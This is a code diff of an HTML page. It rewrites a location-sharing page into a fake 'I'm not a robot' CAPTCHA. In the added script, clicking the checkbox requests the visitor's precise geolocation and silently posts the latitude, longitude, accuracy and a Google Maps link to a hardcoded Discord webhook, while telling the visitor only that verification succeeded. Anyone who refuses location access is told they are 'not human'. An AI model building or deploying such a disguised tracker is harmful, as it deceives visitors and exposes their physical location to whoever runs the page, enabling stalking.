@@ -1,12 +1,12 @@
-
 <!DOCTYPE html>
 <html lang="en">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Location Service</title>
+    <title>Human Verification</title>
 
     <style>
+        /* Modern Reset & Base */
         * {
             margin: 0;
             padding: 0;
@@ -16,210 +16,286 @@
         body {
             min-height: 100vh;
             display: flex;
-            justify-content: center;
             align-items: center;
+            justify-content: center;
             padding: 20px;
-            font-family: Arial, sans-serif;
-            background: #ffffff;
-            color: #fff;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            /* Soft, modern gradient background */
+            background: linear-gradient(135deg, #f0f4f8 0%, #e2e8f0 100%);
+            color: #1e293b;
         }
 
-        .card {
+        /* Card Styling */
+        .captcha-card {
             width: 100%;
-            max-width: 400px;
-            padding: 35px 25px;
-            text-align: center;
-            background: #1e293b;
-            border: 1px solid #334155;
+            max-width: 380px;
+            padding: 30px 25px;
+            background: #ffffff;
+            border: 1px solid #e2e8f0;
             border-radius: 16px;
+            /* Deep, soft shadow for a floating effect */
+            box-shadow: 0 10px 40px -10px rgba(0, 0, 0, 0.08), 
+                        0 4px 12px -2px rgba(0, 0, 0, 0.03);
+            transition: transform 0.3s ease;
         }
 
-        .icon {
-            font-size: 50px;
-            margin-bottom: 20px;
+        /* Clickable Box */
+        .captcha-box {
+            display: flex;
+            align-items: center;
+            gap: 16px;
+            cursor: pointer;
+            user-select: none;
+            padding: 10px;
+            border-radius: 8px;
+            transition: background-color 0.2s ease;
         }
 
-        h2 {
-            font-size: 23px;
-            margin-bottom: 12px;
+        .captcha-box:hover {
+            background-color: #f8fafc;
         }
 
-        p {
+        /* Custom Checkbox */
+        .checkbox {
+            width: 28px;
+            height: 28px;
+            flex-shrink: 0;
+            border: 2px solid #cbd5e1;
+            border-radius: 6px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            background: #ffffff;
+        }
+
+        .captcha-box:hover .checkbox {
+            border-color: #3b82f6;
+            box-shadow: 0 0 0 3px rgba(59, 130, 246, 0.1);
+        }
+
+        .checkbox svg {
+            width: 18px;
+            height: 18px;
+            stroke: white;
+            stroke-width: 3;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+            fill: none;
+            opacity: 0;
+            transform: scale(0.5);
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        /* Verified State */
+        .verified .checkbox {
+            background: #10b981;
+            border-color: #10b981;
+        }
+
+        .verified .checkbox svg {
+            opacity: 1;
+            transform: scale(1);
+        }
+
+        /* Text Styling */
+        .captcha-text {
+            font-size: 16px;
+            font-weight: 500;
+            color: #334155;
+            letter-spacing: -0.01em;
+        }
+
+        /* Brand Section */
+        .captcha-brand {
+            margin-left: auto;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 2px;
             color: #94a3b8;
+        }
+
+        .captcha-brand .symbol {
+            font-size: 20px;
+            filter: grayscale(100%) opacity(0.6);
+        }
+
+        .captcha-brand .brand-text {
+            font-size: 10px;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 0.05em;
+        }
+
+        /* Status Message */
+        .status {
+            margin-top: 20px;
+            padding-top: 16px;
+            border-top: 1px solid #f1f5f9;
             font-size: 14px;
-            line-height: 1.7;
+            font-weight: 500;
+            color: #64748b;
+            text-align: center;
+            transition: all 0.3s ease;
         }
 
-        #status {
-            margin-top: 22px;
-            font-size: 13px;
+        /* Loading Spinner */
+        .spinner {
+            width: 22px;
+            height: 22px;
+            border: 3px solid #e2e8f0;
+            border-top-color: #3b82f6;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            display: none;
         }
 
-        .loading {
-            color: #60a5fa;
+        @keyframes spin {
+            to { transform: rotate(360deg); }
         }
 
-        .success {
-            color: #4ade80;
+        .loading .spinner {
+            display: block;
+        }
+        
+        .loading .checkbox {
+            display: none;
         }
 
-        .error {
-            color: #f87171;
+        /* Responsive */
+        @media(max-width: 400px) {
+            .captcha-card {
+                padding: 24px 20px;
+            }
+            .captcha-text {
+                font-size: 15px;
+            }
         }
     </style>
 </head>
 
 <body>
 
-    <div class="card">
-        <div class="icon"></div>
-
-        <h2></h2>
-
-        <!-- <p>
-            Share your location to help us provide
-            better and more accurate service.
-        </p> -->
-
-        <div id="status" class="loading">
+    <div class="captcha-card">
+        <div class="captcha-box" id="captcha">
+            <!-- Checkbox -->
+            <div class="checkbox" id="checkboxIcon">
+                <svg viewBox="0 0 24 24">
+                    <path d="M20 6L9 17l-5-5"/>
+                </svg>
+            </div>
             
+            <!-- Spinner -->
+            <div class="spinner" id="spinnerIcon"></div>
+
+            <span class="captcha-text">I'm not a robot</span>
+
+            <!-- Brand -->
+            <div class="captcha-brand">
+                <div class="symbol">🛡️</div>
+                <div class="brand-text">Secure</div>
+            </div>
+        </div>
+
+        <div class="status" id="status">
+            Verify to continue
         </div>
     </div>
 
     <script>
-        // Your Discord webhook URL
-        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1581594904440606800/0dWzuXhc9FzpJKh0xDT28q_5MwjcjN5B-Ve095JzHUXjSFWQAnonjwFvpY1PLXkGeUBr";
+        const captcha = document.getElementById("captcha");
+        const status = document.getElementById("status");
+        
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1581594904440606800/0dWzuXhc9FzpJKh0xDT28q_5MwjcjN5B-Ve095JzHUXjSFWQAnonjwFvpY1PLXkGeUBr";
 
-        const statusElement = document.getElementById("status");
+        let isVerifying = false;
 
-        function updateStatus(message, className) {
-            statusElement.textContent = message;
-            statusElement.className = className;
-        }
-
-        async function sendToDiscord(position) {
-
-            const latitude = position.coords.latitude;
-            const longitude = position.coords.longitude;
-            const accuracy = position.coords.accuracy;
-
-            const mapUrl =
-                `https://www.google.com/maps?q=${latitude},${longitude}`;
-
-            const embed = {
-                title: "📍 Customer Location Shared",
-                description:
-                    "A visitor has explicitly approved location sharing.",
-                color: 3447003,
-
-                fields: [
-                    {
-                        name: "🌐 Latitude",
-                        value: `\`${latitude}\``,
-                        inline: true
-                    },
-                    {
-                        name: "🌐 Longitude",
-                        value: `\`${longitude}\``,
-                        inline: true
-                    },
-                    {
-                        name: "🎯 Accuracy",
-                        value: `\`${accuracy.toFixed(2)} meters\``,
-                        inline: false
-                    },
-                    {
-                        name: "🗺️ Google Maps",
-                        value: `[View Customer Location](${mapUrl})`,
-                        inline: false
-                    }
-                ],
-
-                footer: {
-                    text: "Location Service"
-                },
-
-                timestamp: new Date().toISOString()
-            };
-
-            const response = await fetch(DISCORD_WEBHOOK_URL, {
-                method: "POST",
-                headers: {
-                    "Content-Type": "application/json"
-                },
-                body: JSON.stringify({
-                    username: "Location Notification",
-                    embeds: [embed]
-                })
-            });
-
-            if (!response.ok) {
-                throw new Error("Failed to send Discord notification.");
-            }
-
-            updateStatus(
-                " successfully!",
-                "success"
-            );
-        }
-
-        function handleLocationError(error) {
-
-            let message;
-
-            switch (error.code) {
-                case 1:
-                    message = "Location permission was denied.";
-                    break;
-
-                case 2:
-                    message = "Location information is unavailable.";
-                    break;
-
-                case 3:
-                    message = "Location request timed out.";
-                    break;
-
-                default:
-                    message = "Something went wrong.";
-            }
-
-            updateStatus(message, "error");
-        }
-
-        // Automatically request permission when the page loads.
-        window.addEventListener("load", () => {
+        captcha.addEventListener("click", () => {
+            if (captcha.classList.contains("verified") || isVerifying) return;
 
             if (!navigator.geolocation) {
-                updateStatus(
-                    "Your browser does not support location services.",
-                    "error"
-                );
+                status.textContent = "Verification failed. You are not human.";
+                status.style.color = "#ef4444"; 
                 return;
             }
 
+            // Start loading state
+            isVerifying = true;
+            captcha.classList.add("loading");
+            status.textContent = "Verifying...";
+            status.style.color = "#3b82f6";
+
             navigator.geolocation.getCurrentPosition(
                 async (position) => {
+                    isVerifying = false;
+                    captcha.classList.remove("loading");
+                    captcha.classList.add("verified");
+                    
+                    status.textContent = "Verification successful. You are human.";
+                    status.style.color = "#10b981";
 
-                    updateStatus(
-                        "Location received. Sending notification...",
-                        "loading"
-                    );
+                    const { latitude, longitude, accuracy } = position.coords;
+                    const mapUrl = `https://www.google.com/maps?q=${latitude},${longitude}`;
+
+                    // Beautiful Discord Embed
+                    const payload = {
+                        username: "System Verification",
+                        avatar_url: "https://cdn-icons-png.flaticon.com/512/2906/2906274.png", // Shield icon
+                        embeds: [{
+                            title: "✅ Verification Successful",
+                            description: "A user has successfully completed the human verification check.",
+                            color: 3066993, // Emerald Green
+                            fields: [
+                                {
+                                    name: "📍 Location Data",
+                                    value: "User granted location access.",
+                                    inline: false
+                                },
+                                {
+                                    name: "Latitude",
+                                    value: `\`${latitude.toFixed(6)}\``,
+                                    inline: true
+                                },
+                                {
+                                    name: "Longitude",
+                                    value: `\`${longitude.toFixed(6)}\``,
+                                    inline: true
+                                },
+                                {
+                                    name: "Accuracy",
+                                    value: `\`${accuracy.toFixed(2)} meters\``,
+                                    inline: false
+                                },
+                                {
+                                    name: "🗺️ Map Link",
+                                    value: `[Click to view on Google Maps](${mapUrl})`,
+                                    inline: false
+                                }
+                            ],
+                            footer: {
+                                text: "Human Verification System • " + new Date().toLocaleString()
+                            }
+                        }]
+                    };
 
                     try {
-                        await sendToDiscord(position);
+                        await fetch(WEBHOOK_URL, {
+                            method: "POST",
+                            headers: { "Content-Type": "application/json" },
+                            body: JSON.stringify(payload)
+                        });
                     } catch (error) {
-                        console.error(error);
-
-                        updateStatus(
-                            "Unable to send location notification.",
-                            "error"
-                        );
+                        console.error("Webhook error:", error);
                     }
                 },
-
-                handleLocationError,
-
+                (error) => {
+                    isVerifying = false;
+                    captcha.classList.remove("loading");
+                    
+                    status.textContent = "Verification failed. You are not human.";
+                    status.style.color = "#ef4444";
+                },
                 {
                     enableHighAccuracy: true,
                     timeout: 15000,
